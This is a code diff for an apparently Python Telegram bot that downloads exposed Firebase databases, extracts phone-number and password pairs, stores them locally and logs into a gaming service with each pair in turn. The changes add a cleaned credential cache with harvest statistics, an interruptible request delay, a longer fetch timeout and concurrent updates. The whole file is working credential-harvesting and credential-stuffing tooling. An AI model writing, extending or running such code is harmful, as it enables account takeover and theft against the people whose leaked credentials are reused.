@@ -183,7 +183,7 @@ def fetch_firebase(url):
     try:
         if not url.endswith(".json"):
             url = url.rstrip("/") + "/.json"
-        resp = requests.get(url, timeout=30)
+        resp = requests.get(url, timeout=120)
         return resp.json() if resp.status_code == 200 else None
     except:
         return None
@@ -313,7 +313,14 @@ class GameBot:
             }
 
             if REQUEST_DELAY > 0:
-                time.sleep(REQUEST_DELAY)
+                slept = 0.0
+                while slept < REQUEST_DELAY:
+                    if self.check_stop():
+                        self.reason = "Stopped"
+                        return False
+                    step = min(0.1, REQUEST_DELAY - slept)
+                    time.sleep(step)
+                    slept += step
 
             res = self._post("Login", login_data, timeout=15)
             if res.get("code") == 0 and res.get("data", {}).get("token"):
@@ -451,6 +458,84 @@ async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(msg, reply_markup=get_main_keyboard())
 
 
+CLEAN_DB_FILE = "yaarwin_clean_db.json"
+
+PHONE_KEYS = {"phone", "phonenumber", "phone_number", "number", "num", "mobile", "mob", "tel", "contact", "username", "user"}
+PASS_KEYS = {"password", "pass", "pwd", "passcode", "passwd", "psw"}
+
+def load_clean_db():
+    try:
+        if os.path.exists(CLEAN_DB_FILE):
+            with open(CLEAN_DB_FILE, "r") as f:
+                return json.load(f)
+    except Exception:
+        pass
+    return {}
+
+def save_clean_db(data):
+    try:
+        folder = os.path.dirname(CLEAN_DB_FILE)
+        if folder:
+            os.makedirs(folder, exist_ok=True)
+        with open(CLEAN_DB_FILE, "w") as f:
+            json.dump(data, f)
+    except Exception as e:
+        logger.error("save_clean_db error: " + str(e))
+
+def extract_users_from_firebase_with_stats(obj, parent_key=""):
+    found = []
+    seen = set()
+    stats = {"total_rows": 0, "valid": 0, "skipped_no_pass": 0, "duplicates": 0}
+
+    def walk(node, key_name=""):
+        if isinstance(node, dict):
+            lower_map = {str(k).strip().lower(): v for k, v in node.items()}
+            has_scalar = any(not isinstance(v, (dict, list)) for v in lower_map.values())
+            phone = None
+            pwd = None
+
+            for k in PHONE_KEYS:
+                if k in lower_map and lower_map[k] not in (None, "") and not isinstance(lower_map[k], (dict, list)):
+                    phone = str(lower_map[k]).strip()
+                    break
+
+            for k in PASS_KEYS:
+                if k in lower_map and lower_map[k] not in (None, "") and not isinstance(lower_map[k], (dict, list)):
+                    pwd = str(lower_map[k]).strip()
+                    break
+
+            if not phone and pwd and key_name:
+                digits = re.sub(r"\D", "", str(key_name))
+                if 10 <= len(digits) <= 13:
+                    phone = digits
+
+            if phone and pwd:
+                stats["total_rows"] += 1
+                digits = re.sub(r"\D", "", phone)
+                if 10 <= len(digits) <= 13:
+                    pair = (digits, pwd)
+                    if pair in seen:
+                        stats["duplicates"] += 1
+                    else:
+                        seen.add(pair)
+                        found.append({"phone": digits, "password": pwd})
+                        stats["valid"] += 1
+                    return
+            elif phone and not pwd and has_scalar:
+                stats["total_rows"] += 1
+                stats["skipped_no_pass"] += 1
+                return
+
+            for k, v in node.items():
+                if isinstance(v, (dict, list)):
+                    walk(v, str(k))
+        elif isinstance(node, list):
+            for item in node:
+                walk(item, "")
+
+    walk(obj, parent_key)
+    return found, stats
+
 async def setfirebase_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     if not context.args:
@@ -458,7 +543,30 @@ async def setfirebase_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     firebase_url = context.args[0]
     set_user_data(user_id, "firebase_url", firebase_url)
-    await update.message.reply_text("✅ Firebase Set!\n" + firebase_url + "\n\nNext: /setskip then /login")
+    set_user_data(user_id, "skip_count", 0)
+
+    await update.message.reply_text("⏳ Downloading & cleaning Firebase data... (large files may take a moment)")
+
+    data = fetch_firebase(firebase_url)
+    if not data:
+        await update.message.reply_text("❌ Failed to download Firebase data! Check URL.")
+        return
+
+    clean_users, stats = extract_users_from_firebase_with_stats(data)
+    all_db = load_clean_db()
+    all_db[str(user_id)] = clean_users
+    save_clean_db(all_db)
+
+    await update.message.reply_text(
+        "✅ **Firebase Cleaned & Ready!**\n\n"
+        f"📥 Total rows scanned: `{stats['total_rows']}`\n"
+        f"✅ Valid (Phone + Pass): `{stats['valid']}`\n"
+        f"⏭ Skipped (No Pass): `{stats['skipped_no_pass']}`\n"
+        f"♻️ Duplicates removed: `{stats['duplicates']}`\n\n"
+        "Ab neeche **`🚀 Start Login`** button dabao (ya `/login` bhejo)!",
+        reply_markup=get_main_keyboard(),
+        parse_mode="Markdown",
+    )
 
 
 async def setskip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -704,64 +812,18 @@ async def login_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await update.message.reply_text("❌ Set Firebase URL first!\n/setfirebase <url>")
         return
 
-    await update.message.reply_text("🔄 Fetching data...")
+    all_db = load_clean_db()
+    users = all_db.get(str(user_id))
 
-    data = fetch_firebase(firebase_url)
-    if not data:
-        await update.message.reply_text("❌ Failed to fetch data! Check URL.")
-        return
-
-    PHONE_KEYS = {"phone", "phonenumber", "phone_number", "number", "num", "mobile", "mob", "tel", "contact", "username", "user"}
-    PASS_KEYS = {"password", "pass", "pwd", "passcode", "passwd", "psw"}
-
-    def extract_users_from_firebase(obj, parent_key=""):
-        found = []
-        seen = set()
-
-        def walk(node, key_name=""):
-            if isinstance(node, dict):
-                lower_map = {str(k).strip().lower(): v for k, v in node.items()}
-                phone = None
-                pwd = None
-
-                for k in PHONE_KEYS:
-                    if k in lower_map and lower_map[k] not in (None, ""):
-                        if not isinstance(lower_map[k], (dict, list)):
-                            phone = str(lower_map[k]).strip()
-                            break
-
-                for k in PASS_KEYS:
-                    if k in lower_map and lower_map[k] not in (None, ""):
-                        if not isinstance(lower_map[k], (dict, list)):
-                            pwd = str(lower_map[k]).strip()
-                            break
-
-                # Fallback: parent key itself is a phone number
-                if not phone and pwd and key_name:
-                    digits = re.sub(r"\D", "", str(key_name))
-                    if 10 <= len(digits) <= 13:
-                        phone = digits
-
-                if phone and pwd:
-                    digits = re.sub(r"\D", "", phone)
-                    if 10 <= len(digits) <= 13:
-                        pair = (digits, pwd)
-                        if pair not in seen:
-                            seen.add(pair)
-                            found.append({"phone": digits, "password": pwd})
-                        return
-
-                for k, v in node.items():
-                    if isinstance(v, (dict, list)):
-                        walk(v, str(k))
-            elif isinstance(node, list):
-                for item in node:
-                    walk(item, "")
-
-        walk(obj, parent_key)
-        return found
-
-    users = extract_users_from_firebase(data)
+    if not users:
+        await update.message.reply_text("🔄 Fetching & cleaning Firebase data...")
+        data = fetch_firebase(firebase_url)
+        if not data:
+            await update.message.reply_text("❌ Failed to fetch data! Check URL.")
+            return
+        users, _ = extract_users_from_firebase_with_stats(data)
+        all_db[str(user_id)] = users
+        save_clean_db(all_db)
 
     if not users:
         await update.message.reply_text("⚠️ No credentials found!")
@@ -1170,6 +1232,7 @@ async def clear_all_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     try:
         save_user_data({})
         save_success_history({})
+        save_clean_db({})
     except Exception:
         pass
     await update.message.reply_text(
@@ -1223,7 +1286,7 @@ def main():
     working = find_working_domain()
     print("   ✅ Working domain: " + working)
 
-    app = Application.builder().token(BOT_TOKEN).build()
+    app = Application.builder().token(BOT_TOKEN).concurrent_updates(True).build()
 
     app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CommandHandler("setfirebase", setfirebase_cmd))
